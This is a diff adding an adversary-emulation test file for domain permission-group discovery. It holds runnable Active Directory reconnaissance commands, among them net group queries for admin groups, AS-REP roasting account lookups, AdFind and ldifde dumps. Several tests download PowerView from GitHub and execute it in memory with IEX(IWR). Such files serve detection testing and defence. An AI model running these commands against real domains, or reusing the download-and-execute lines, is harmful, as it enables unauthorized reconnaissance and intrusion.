@@ -1,0 +1,195 @@
+technique_id: T1069.002
+name: 'Permission Groups Discovery: Domain Groups'
+platform: windows
+tests:
+- name: Basic Permission Groups Discovery Windows (Domain)
+  description: 'Basic Permission Groups Discovery for Windows. This test will display
+    some errors if run on a computer not connected to a domain. Upon execution, domain
+
+    information will be displayed.'
+  command: 'net localgroup
+
+    net group /domain
+
+    net group "enterprise admins" /domain
+
+    net group "domain admins" /domain
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Permission Groups Discovery PowerShell (Domain)
+  description: 'Permission Groups Discovery utilizing PowerShell. This test will display
+    some errors if run on a computer not connected to a domain. Upon execution, domain
+
+    information will be displayed.'
+  command: 'get-ADPrincipalGroupMembership #{user} | select name
+
+    '
+  cleanup: ''
+  input_arguments:
+    user:
+      description: User to identify what groups a user is a member of
+      type: string
+      default: $env:USERNAME
+- name: Elevated group enumeration using net group (Domain)
+  description: 'Runs "net group" command including command aliases and loose typing
+    to simulate enumeration/discovery of high value domain groups. This
+
+    test will display some errors if run on a computer not connected to a domain.
+    Upon execution, domain information will be displayed.'
+  command: 'net groups "Account Operators" /domain
+
+    net groups "Exchange Organization Management" /domain
+
+    net group "BUILTIN\Backup Operators" /domain
+
+    net group "Domain Admins" /domain
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Find machines where user has local admin access (PowerView)
+  description: Find machines where user has local admin access (PowerView). Upon execution,
+    progress and info about each host in the domain being scanned will be displayed.
+  command: '[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    IEX (IWR ''https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f94a5d298a1b4c5dfb1f30a246d9c73d13b22888/Recon/PowerView.ps1''
+    -UseBasicParsing); Find-LocalAdminAccess -Verbose
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Find local admins on all machines in domain (PowerView)
+  description: Enumerates members of the local Administrators groups across all machines
+    in the domain. Upon execution, information about each machine will be displayed.
+  command: '[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    IEX (IWR ''https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f94a5d298a1b4c5dfb1f30a246d9c73d13b22888/Recon/PowerView.ps1''
+    -UseBasicParsing); Invoke-EnumerateLocalAdmin  -Verbose
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Find Local Admins via Group Policy (PowerView)
+  description: takes a computer and determines who has admin rights over it through
+    GPO enumeration. Upon execution, information about the machine will be displayed.
+  command: '[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    IEX (IWR ''https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f94a5d298a1b4c5dfb1f30a246d9c73d13b22888/Recon/PowerView.ps1''
+    -UseBasicParsing); Find-GPOComputerAdmin -ComputerName #{computer_name} -Verbose
+
+    '
+  cleanup: ''
+  input_arguments:
+    computer_name:
+      description: hostname of the computer to analyze
+      type: path
+      default: $env:COMPUTERNAME
+- name: Enumerate Users Not Requiring Pre Auth (ASRepRoast)
+  description: When successful, accounts that do not require kerberos pre-auth will
+    be returned
+  command: 'get-aduser -f * -pr DoesNotRequirePreAuth | where {$_.DoesNotRequirePreAuth
+    -eq $TRUE}
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Adfind - Query Active Directory Groups
+  description: 'Adfind tool can be used for reconnaissance in an Active directory
+    environment. This example has been documented by ransomware actors enumerating
+    Active Directory Groups
+
+    reference- http://www.joeware.net/freetools/tools/adfind/, https://www.fireeye.com/blog/threat-research/2019/04/pick-six-intercepting-a-fin6-intrusion.html'
+  command: '"PathToAtomicsFolder\..\ExternalPayloads\AdFind.exe" -f (objectcategory=group)
+    #{optional_args}
+
+    '
+  cleanup: ''
+  input_arguments:
+    optional_args:
+      description: Allows defining arguments to add to the adfind command to tailor
+        it to the specific needs of the environment. Use "-arg" notation to add arguments
+        separated by spaces.
+      type: string
+      default: null
+- name: Enumerate Active Directory Groups with Get-AdGroup
+  description: 'The following native test will utilize Get-AdGroup to enumerate groups
+    within Active Directory.
+
+    Upon successful execution a listing of groups will output with their paths in
+    AD.
+
+    Reference: https://docs.microsoft.com/en-us/powershell/module/activedirectory/get-adgroup?view=windowsserver2022-ps'
+  command: 'Get-AdGroup -Filter *
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Enumerate Active Directory Groups with ADSISearcher
+  description: 'The following native test will utilize ADSISearcher to enumerate groups
+    within Active Directory.
+
+    Upon successful execution a listing of groups will output with their paths in
+    AD.
+
+    Reference: https://devblogs.microsoft.com/scripting/use-the-powershell-adsisearcher-type-accelerator-to-search-active-directory/'
+  command: '([adsisearcher]"objectcategory=group").FindAll(); ([adsisearcher]"objectcategory=group").FindOne()
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Get-ADUser Enumeration using UserAccountControl flags (AS-REP Roasting)
+  description: 'When successful, accounts that do not require kerberos pre-auth will
+    be returned.
+
+    Reference: https://m0chan.github.io/2019/07/31/How-To-Attack-Kerberos-101.html'
+  command: 'Get-ADUser -Filter ''useraccountcontrol -band 4194304'' -Properties useraccountcontrol
+    | Format-Table name
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Get-DomainGroupMember with PowerView
+  description: Utilizing PowerView, run Get-DomainGroupMember to identify domain users.
+    Upon execution, progress and info about groups within the domain being scanned
+    will be displayed.
+  command: '[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    IEX (IWR ''https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1''
+    -UseBasicParsing); Get-DomainGroupMember "Domain Admins"
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Get-DomainGroup with PowerView
+  description: Utilizing PowerView, run Get-DomainGroup to identify the domain groups.
+    Upon execution, Groups within the domain will be listed.
+  command: '[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    IEX (IWR ''https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1''
+    -UseBasicParsing); Get-DomainGroup -verbose
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Active Directory Enumeration with LDIFDE
+  description: 'Output information from Active Directory to a specified file. [Ldifde](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2012-R2-and-2012/cc731033(v=ws.11))
+    is a CLI tool for creating, modifying and deleting directory objects.
+
+    The test is derived from the CISA Report on Voly Typhoon. Reference: https://media.defense.gov/2023/May/24/2003229517/-1/-1/0/CSA_Living_off_the_Land.PDF'
+  command: 'ldifde.exe -f #{output_path}\#{output_file} -p subtree
+
+    '
+  cleanup: 'del #{output_path}\#{output_file}
+
+    '
+  input_arguments:
+    output_path:
+      description: Path to the file that ldifde will output
+      type: path
+      default: C:\Windows\temp
+    output_file:
+      description: The filename to be created by ldifde
+      type: string
+      default: atomic_ldifde.txt
